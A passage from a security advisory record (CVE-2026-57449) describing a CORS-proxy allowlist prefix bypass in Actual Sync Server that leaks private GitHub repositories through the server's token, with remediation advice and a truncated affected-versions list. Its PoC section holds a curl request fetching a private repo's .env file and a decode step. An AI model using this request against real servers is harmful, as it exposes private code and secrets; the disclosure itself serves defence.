@@ -1,0 +1,632 @@
+advisory_id: GHSA-m62c-5q34-f3cf
+datasource_id: github_osv/GHSA-m62c-5q34-f3cf
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-m62c-5q34-f3cf/GHSA-m62c-5q34-f3cf.json
+aliases:
+  - CVE-2026-57449
+summary: |
+  Actual Sync Server: CORS Proxy GitHub API Allowlist Prefix Bypass Leaks Private Repositories Through the Server GitHub Token
+  ## Summary
+
+  Actual Sync Server's CORS proxy is intended to let authenticated users fetch resources only from repositories listed in the official plugin allowlist. When `ACTUAL_GITHUB_TOKEN` is configured, the proxy automatically attaches the server's GitHub token to GitHub requests.
+
+  The GitHub API allowlist check uses a raw `startsWith()` prefix test for `/repos/{owner}/{repo}` without requiring a path boundary after the repository name. If an allowlisted public plugin repository is `https://github.com/acme/plugin`, the proxy also accepts GitHub API URLs such as:
+
+  ```text
+  https://api.github.com/repos/acme/plugin-private/contents/.env
+  https://api.github.com/repos/acme/plugin-secrets/actions/secrets
+  https://api.github.com/repos/acme/plugin-internal/releases
+  ```
+
+  Those URLs are outside the allowlisted repository but still pass because their API path starts with `/repos/acme/plugin`. The proxy then forwards the request with the server's `ACTUAL_GITHUB_TOKEN`, allowing any authenticated Actual user to read private GitHub resources reachable by that token.
+
+  ## Affected Endpoint
+
+  - `GET /cors-proxy?url=...`
+
+  This endpoint is mounted only when:
+
+  ```js
+  if (config.get('corsProxy.enabled')) {
+    app.use('/cors-proxy', corsApp.handlers);
+  }
+  ```
+
+  Source: `packages/sync-server/src/app.ts:68-70`
+
+  ## Details
+
+  The CORS proxy is disabled by default but can be enabled through `ACTUAL_CORS_PROXY_ENABLED`. The GitHub token is configured through `ACTUAL_GITHUB_TOKEN`:
+
+  ```js
+  github: {
+    token: {
+      doc: 'GitHub Personal Access Token for API authentication.',
+      format: String,
+      default: '',
+      env: 'ACTUAL_GITHUB_TOKEN',
+    },
+  },
+  corsProxy: {
+    enabled: {
+      doc: 'Enable the CORS proxy endpoint.',
+      format: Boolean,
+      default: false,
+      env: 'ACTUAL_CORS_PROXY_ENABLED',
+    },
+  },
+  ```
+
+  Source: `packages/sync-server/src/load-config.js:280-296`
+
+  The proxy fetches the plugin allowlist and stores repository URLs:
+
+  ```js
+  const response = await fetch(
+    'https://raw.githubusercontent.com/actualbudget/plugin-store/refs/heads/main/plugins.json',
+  );
+  ...
+  const plugins = await response.json();
+  allowlistedRepos = plugins.map(plugin => plugin.url);
+  ```
+
+  Source: `packages/sync-server/src/app-cors-proxy.js:43-50`
+
+  The GitHub API check accepts any path that starts with `/repos/${repoOwner}/${repoName}`:
+
+  ```js
+  for (const repoUrl of allowlistedRepos) {
+    const { pathname } = new URL(repoUrl);
+    const [, repoOwner, repoName] = pathname.split('/');
+
+    if (
+      targetUrl === repoUrl ||
+      targetUrl.startsWith(repoUrl + '/') ||
+      (hostname === 'api.github.com' &&
+        url.pathname.startsWith(`/repos/${repoOwner}/${repoName}`)) ||
+      ...
+    ) {
+      return true;
+    }
+  }
+  ```
+
+  Source: `packages/sync-server/src/app-cors-proxy.js:84-99`
+
+  For `api.github.com`, there is no delimiter after `repoName`. This means an allowlisted repo named `plugin` authorizes API requests for `plugin-private`, `plugin-secrets`, `plugin-internal`, and any other repository under the same owner whose name starts with `plugin`.
+
+  After this incorrect allowlist decision, the proxy attaches the server's GitHub token:
+
+  ```js
+  const githubToken = config.get('github.token');
+  if (
+    githubToken &&
+    (url.hostname === 'api.github.com' ||
+      url.hostname === 'raw.githubusercontent.com' ||
+      (url.hostname === 'github.com' && url.pathname.includes('/releases/')))
+  ) {
+    requestHeaders['Authorization'] = `Bearer ${githubToken}`;
+    requestHeaders['User-Agent'] = 'Actual-Budget-Plugin-System';
+  }
+  ```
+
+  Source: `packages/sync-server/src/app-cors-proxy.js:192-201`
+
+  Therefore the vulnerable flow is:
+
+  1. A public plugin repository is allowlisted, for example `https://github.com/acme/plugin`.
+  2. The same owner has a private repository with a prefix-matching name, for example `acme/plugin-private`.
+  3. The Actual server has `ACTUAL_CORS_PROXY_ENABLED=true`.
+  4. The Actual server has `ACTUAL_GITHUB_TOKEN` with access to `acme/plugin-private`.
+  5. Any authenticated Actual user calls:
+
+  ```text
+  /cors-proxy?url=https://api.github.com/repos/acme/plugin-private/contents/.env
+  ```
+
+  6. `isUrlAllowed()` returns true because `/repos/acme/plugin-private/...` starts with `/repos/acme/plugin`.
+  7. The proxy sends the request to GitHub with the server token.
+  8. The response is returned to the low-privileged Actual user.
+
+  ## PoC
+
+  ### Preconditions
+
+  1. `ACTUAL_CORS_PROXY_ENABLED=true`.
+  2. `ACTUAL_GITHUB_TOKEN` is configured and can read a private repo.
+  3. The official plugin allowlist contains a public repo whose owner and repo name are a prefix of the private target repo.
+  4. The attacker has any valid Actual session token.
+
+  Example:
+
+  - Allowlisted public repo: `https://github.com/acme/plugin`
+  - Private target repo: `https://github.com/acme/plugin-private`
+  - Private file: `.env`
+
+  ### Manual Reproduction
+
+  Step 1: Request a private repo file through the Actual CORS proxy:
+
+  ```bash
+  curl -s "http://TARGET_HOST:5006/cors-proxy?url=https://api.github.com/repos/acme/plugin-private/contents/.env" \
+    -H "X-Actual-Token: LOW_PRIVILEGED_ACTUAL_SESSION"
+  ```
+
+  Vulnerable result:
+
+  ```json
+  {
+    "name": ".env",
+    "path": ".env",
+    "encoding": "base64",
+    "content": "UFJPRF9EQl9QQVNTV09SRD0uLi4="
+  }
+  ```
+
+  Step 2: Decode the returned `content` field:
+
+  ```bash
+  echo "UFJPRF9EQl9QQVNTV09SRD0uLi4=" | base64 -d
+  ```
+
+  Example decoded output:
+
+  ```text
+  PROD_DB_PASSWORD=...
+  ```
+
+  ### Python PoC
+
+  Attached separately as `poc_actual_cors_proxy_github_prefix_bypass.py`.
+
+  The PoC does not need the GitHub token. It uses the target Actual server as the oracle: if the server token can access the prefix-matched private repository, GitHub's API response is returned to the low-privileged Actual user.
+
+  ## Impact
+
+  - Any authenticated Actual user can use the server's GitHub token against prefix-matched repositories outside the plugin allowlist.
+  - Private source code, repository metadata, release data, deployment files, and accidentally committed secrets can be exposed.
+  - If the token has broad organization or user repository read permissions, a public allowlisted plugin repo can become a stepping stone to multiple private repos sharing the same name prefix.
+  - Exposed repository secrets or deployment material may enable follow-on compromise of production infrastructure or supply-chain release assets.
+
+  ## Recommended Remediation
+
+  - Parse and compare GitHub API repository path segments exactly.
+  - Replace:
+
+  ```js
+  url.pathname.startsWith(`/repos/${repoOwner}/${repoName}`)
+  ```
+
+  with an exact boundary-aware check:
+
+  ```js
+  url.pathname === `/repos/${repoOwner}/${repoName}` ||
+  url.pathname.startsWith(`/repos/${repoOwner}/${repoName}/`)
+  ```
+
+  - Apply the same boundary discipline to every allowlist branch.
+  - Add regression tests showing that an allowlisted `owner/plugin` does not authorize `owner/plugin-private`.
+  - Consider never attaching `ACTUAL_GITHUB_TOKEN` for user-driven proxy requests unless the requested repo exactly matches an allowlisted repository.
+impacted_packages:
+  - purl: pkg:npm/%40actual-app/sync-server
+    affected_versions: vers:npm/<=26.6.0
+    fixed_versions: vers:npm/26.7.0
+    affected_packages:
+      - pkg:npm/%40actual-app/sync-server@25.4.0-alpha.0
+      - pkg:npm/%40actual-app/sync-server@25.4.0-alpha.1
+      - pkg:npm/%40actual-app/sync-server@25.4.0-alpha.3
+      - pkg:npm/%40actual-app/sync-server@25.4.0-alpha.4
+      - pkg:npm/%40actual-app/sync-server@25.4.0-alpha.5
+      - pkg:npm/%40actual-app/sync-server@25.4.0-alpha.6
+      - pkg:npm/%40actual-app/sync-server@25.4.0-alpha.7
+      - pkg:npm/%40actual-app/sync-server@25.5.0-alpha.0
+      - pkg:npm/%40actual-app/sync-server@25.5.0-alpha.2
+      - pkg:npm/%40actual-app/sync-server@25.5.0
+      - pkg:npm/%40actual-app/sync-server@25.6.0-nightly.24
+      - pkg:npm/%40actual-app/sync-server@25.6.0
+      - pkg:npm/%40actual-app/sync-server@25.6.1
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250611
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250612
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250613
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250614
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250615
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250616
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250617
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250618
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250619
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250620
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250621
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250622
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250623
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250624
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250625
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250626
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250627
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250628
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250629
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250630
+      - pkg:npm/%40actual-app/sync-server@25.7.0-nightly.20250701
+      - pkg:npm/%40actual-app/sync-server@25.7.0
+      - pkg:npm/%40actual-app/sync-server@25.7.1
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250702
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250703
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250704
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250705
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250706
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250707
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250708
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250709
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250710
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250711
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250712
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250713
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250714
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250715
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250716
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250717
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250718
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250719
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250720
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250721
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250722
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250723
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250724
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250725
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250726
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250727
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250728
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250729
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250730
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250731
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250801
+      - pkg:npm/%40actual-app/sync-server@25.8.0-nightly.20250802
+      - pkg:npm/%40actual-app/sync-server@25.8.0
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250803
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250804
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250805
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250806
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250807
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250808
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250809
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250810
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250811
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250812
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250813
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250814
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250815
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250816
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250817
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250818
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250819
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250820
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250821
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250822
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250823
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250824
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250825
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250826
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250827
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250828
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250829
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250830
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250831
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250901
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250902
+      - pkg:npm/%40actual-app/sync-server@25.9.0-nightly.20250903
+      - pkg:npm/%40actual-app/sync-server@25.9.0
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250904
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250905
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250906
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250907
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250908
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250909
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250910
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250911
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250912
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250913
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250914
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250915
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250916
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250917
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250918
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250919
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250920
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250921
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250922
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250923
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250924
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250925
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250926
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250927
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250928
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250929
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20250930
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20251001
+      - pkg:npm/%40actual-app/sync-server@25.10.0-nightly.20251002
+      - pkg:npm/%40actual-app/sync-server@25.10.0
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251003
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251004
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251005
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251006
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251007
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251008
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251009
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251010
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251011
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251012
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251013
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251014
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251015
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251016
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251017
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251018
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251019
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251020
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251021
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251022
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251023
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251024
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251025
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251026
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251027
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251028
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251029
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251030
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251031
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251101
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251102
+      - pkg:npm/%40actual-app/sync-server@25.11.0-nightly.20251103
+      - pkg:npm/%40actual-app/sync-server@25.11.0
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251104
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251105
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251106
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251107
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251108
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251109
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251110
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251111
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251112
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251113
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251114
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251115
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251116
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251117
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251118
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251119
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251120
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251121
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251122
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251123
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251124
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251125
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251126
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251127
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251128
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251129
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251130
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251201
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251202
+      - pkg:npm/%40actual-app/sync-server@25.12.0-nightly.20251203
+      - pkg:npm/%40actual-app/sync-server@25.12.0
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251204
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251205
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251206
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251207
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251208
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251209
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251210
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251211
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251212
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251213
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251214
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251215
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251216
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251217
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251218
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251219
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251220
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251221
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251222
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251223
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251224
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251225
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251226
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251227
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251228
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251229
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251230
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20251231
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20260101
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20260102
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20260103
+      - pkg:npm/%40actual-app/sync-server@26.1.0-nightly.20260104
+      - pkg:npm/%40actual-app/sync-server@26.1.0
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260105
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260106
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260107
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260108
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260109
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260110
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260111
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260112
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260113
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260114
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260115
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260116
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260117
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260118
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260119
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260120
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260121
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260122
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260123
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260124
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260125
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260126
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260127
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260128
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260129
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260130
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260131
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260201
+      - pkg:npm/%40actual-app/sync-server@26.2.0-nightly.20260202
+      - pkg:npm/%40actual-app/sync-server@26.2.0
+      - pkg:npm/%40actual-app/sync-server@26.2.1
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260203
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260204
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260205
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260206
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260207
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260208
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260209
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260210
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260211
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260212
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260213
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260214
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260215
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260216
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260217
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260218
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260219
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260220
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260221
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260222
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260223
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260224
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260225
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260226
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260227
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260228
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260301
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260302
+      - pkg:npm/%40actual-app/sync-server@26.3.0-nightly.20260303
+      - pkg:npm/%40actual-app/sync-server@26.3.0
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260304
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260305
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260306
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260307
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260308
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260309
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260310
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260311
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260312
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260313
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260314
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260315
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260316
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260317
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260318
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260319
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260320
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260321
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260322
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260323
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260324
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260325
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260326
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260327
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260328
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260329
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260330
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260331
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260401
